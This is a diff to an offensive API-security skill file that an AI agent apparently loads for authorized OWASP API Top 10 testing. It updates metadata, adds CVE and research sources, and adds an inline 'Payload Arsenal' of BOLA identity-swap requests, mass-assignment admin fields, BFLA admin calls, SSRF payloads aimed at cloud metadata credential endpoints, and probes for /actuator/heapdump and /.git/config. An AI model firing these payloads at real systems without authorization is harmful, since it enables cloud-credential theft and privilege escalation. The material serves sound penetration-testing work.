@@ -1,7 +1,7 @@
 ---
 name: godmode-api-security
-description: "OWASP API Security Top 10 (2023) testing for authorized engagements: BOLA/object-level authz (API1), broken authentication (API2), BOPLA / mass assignment / excessive data exposure (API3), unrestricted resource consumption (API4), BFLA / function-level authz (API5), unrestricted access to sensitive business flows (API6), server-side request forgery (API7), security misconfiguration (API8), improper inventory / shadow-zombie endpoints (API9), and unsafe consumption of upstream APIs (API10). Covers REST and gRPC, Swagger/OpenAPI spec discovery and parsing, auth-token handling, and tooling (Postman, kiterunner/kr, Burp, ffuf, mitmproxy). Load when testing any REST/gRPC/JSON API, parsing an OpenAPI/Swagger spec, or triaging a suspected authorization, auth, or data-exposure flaw in an API."
-version: "1.0.0"
+description: "OWASP API Security Top 10 (2023) testing for authorized engagements: BOLA/object-level authz (API1), broken authentication (API2), BOPLA / mass assignment / excessive data exposure (API3), unrestricted resource consumption (API4), BFLA / function-level authz (API5), unrestricted access to sensitive business flows (API6), server-side request forgery (API7), security misconfiguration (API8), improper inventory / shadow-zombie endpoints (API9), and unsafe consumption of upstream APIs (API10). Covers REST, gRPC, GraphQL and JSON APIs, Swagger/OpenAPI spec discovery and parsing, auth-token handling, and tooling (Postman, kiterunner/kr, Burp, ffuf, mitmproxy, arjun). Load when testing any REST/gRPC/JSON API, parsing an OpenAPI/Swagger spec, or triaging a suspected authorization, auth, or data-exposure flaw in an API."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: api
 surface: "REST / gRPC API"
@@ -100,6 +100,17 @@ sources:
   - title: "HackTricks — API / REST testing"
     url: "https://book.hacktricks.xyz/pentesting-web/rest-api-pentesting"
     kind: research
+  - title: "Palo Alto Unit 42 — BOLA vulnerabilities in EasyAppointments (CVE-2023-3287/3288 privilege escalation via POST /admins)"
+    url: "https://unit42.paloaltonetworks.com/bola-vulnerabilities-easyappointments/"
+    date: "2023"
+    kind: research
+  - title: "Mazidi et al. — Mass assignment detection in REST APIs (arXiv:2405.01111)"
+    url: "https://arxiv.org/abs/2405.01111"
+    date: "2024-05"
+    kind: research
+  - title: "OWASP Cheat Sheet — GraphQL Security (batching, introspection, resource limits)"
+    url: "https://cheatsheetseries.owasp.org/cheatsheets/GraphQL_Cheat_Sheet.html"
+    kind: standard
 ---
 
 # API Security — OWASP API Top 10 (2023) Offensive Methodology
@@ -341,12 +352,38 @@ Keep this table dated and sourced; refresh on every `last_verified` bump. Verify
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
 | 2023 | **OWASP API Top 10 2023 restructure** — new API3 BOPLA (merges mass assignment + excessive data exposure), API6 sensitive business flows, API4 renamed "Unrestricted Resource Consumption" | all API testing | Align reports to 2023 IDs — OWASP API Security Project |
-| ongoing | **Mass assignment → privilege escalation** via `role`/`isAdmin`/relational fields in signup & profile-update APIs; seen repeatedly in the wild incl. LLM/app platforms (e.g. CVE-2024-0404 anything-llm `/api/invite/:code` admin-role injection — verify before citing) | REST create/update endpoints | Cobalt "Mass Assignment in the Wild"; OWASP WSTG mass assignment |
+| 2023-06 | **CVE-2023-3287 / CVE-2023-3288 (EasyAppointments)** — BOLA on `POST /admins` and `POST /providers` lets a low-priv user mint an admin/provider → direct privilege escalation (CVSS 9.9 / 7.7). Canonical "BOLA on a create endpoint = privesc" pattern | REST create endpoints with object-type in body | Palo Alto Unit 42 (verify version range before citing) |
+| 2024-05 | **Mass-assignment prevalence study** — 25/100 sampled public REST APIs bound unintended request fields; 9 operations across 6 APIs confirmed exploitable. Confirms BOPLA is common, not theoretical | REST create/update endpoints | Mazidi et al. arXiv:2405.01111 |
+| ongoing | **Mass assignment → privilege escalation** via `role`/`isAdmin`/relational/primary-key fields in signup, profile-update, and import endpoints; implicit upsert can overwrite *other tenants'* objects (cross-workspace takeover). Seen in LLM/app platforms (anything-llm, Flowise DocumentStore — verify CVE/GHSA ID + version before citing) | REST create/update endpoints | Cobalt "Mass Assignment in the Wild"; OWASP WSTG |
 | ongoing | **Kiterunner contextual discovery** — route-schema replay finds shadow/zombie endpoints generic dirbusters miss | API9 inventory gaps | Assetnote Kiterunner |
 | ongoing | **Version-rollback BOLA/BFLA** — `/v1` retains flaws patched in `/v3`; non-prod hosts skip new controls | API9 | OWASP API9:2023 |
 | ongoing | **gRPC reflection enumeration** — `grpcurl list` exposes full method set; same authz bugs as REST | gRPC services | grpcurl docs |
+| ongoing | **GraphQL as an API surface** — introspection dumps the schema; alias/batching bypasses per-request rate limits; node/global IDs leak object references for BOLA | GraphQL endpoints behind the API | OWASP GraphQL Cheat Sheet → pivot to `godmode-graphql` / `godmode-api-abuse` |
 
 ---
+
+## Payload Arsenal
+
+The curated requests above cover the common path. The **full test matrix** — a per-category checklist for all ten OWASP API:2023 risks (BOLA ID-position/verb sweep, mass-assignment field dictionaries per framework, excessive-exposure diffing, BFLA admin-verb guessing, API4 cost/pagination probes, API7 SSRF sink list, API8 misconfig probes incl. Spring actuator/CORS, API9 version-rollback matrix), plus spec-discovery one-liners, gRPC/GraphQL identity-swap recipes, and the gateway path-authz bypass set — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the exhaustive per-risk set for a specific endpoint.
+
+High-signal inline picks (annotated for *why*):
+
+```http
+# BOLA — same object, swapped identity, every verb (200 w/ victim data = confirmed)
+GET|PUT|PATCH|DELETE /api/v1/orders/{A_id}   Authorization: Bearer {B_token}
+# ID in alternate positions a gateway may not guard
+X-Account-Id: {A_id}        ?account_id={A_id}        {"id":"{A_id}"}   vs   {"id":["{A_id}"]}
+# BOPLA mass-assignment field dictionary (add to any create/update body)
+{"role":"admin","isAdmin":true,"is_staff":true,"verified":true,"approved":true,
+ "balance":999999,"account_id":1,"owner":{"id":1},"tenant":"victim","id":1}
+# BFLA — low-priv principal → admin function (guess by symmetry with user verbs)
+POST /api/v1/admin/users/{id}/ban           PUT /api/v1/users/{id}/role {"role":"admin"}
+# API7 SSRF sinks — any URL-valued field
+{"url":"http://169.254.169.254/latest/meta-data/iam/security-credentials/"}
+{"imageUrl":"http://metadata.google.internal/computeMetadata/v1/"}   # GCP (needs header)
+# API8 misconfig quick wins
+/actuator/env  /actuator/heapdump  /api-docs  /v3/api-docs  /.git/config  (+ reflected-Origin CORS)
+```
 
 ## WAF / Filter / Defense Bypass
 
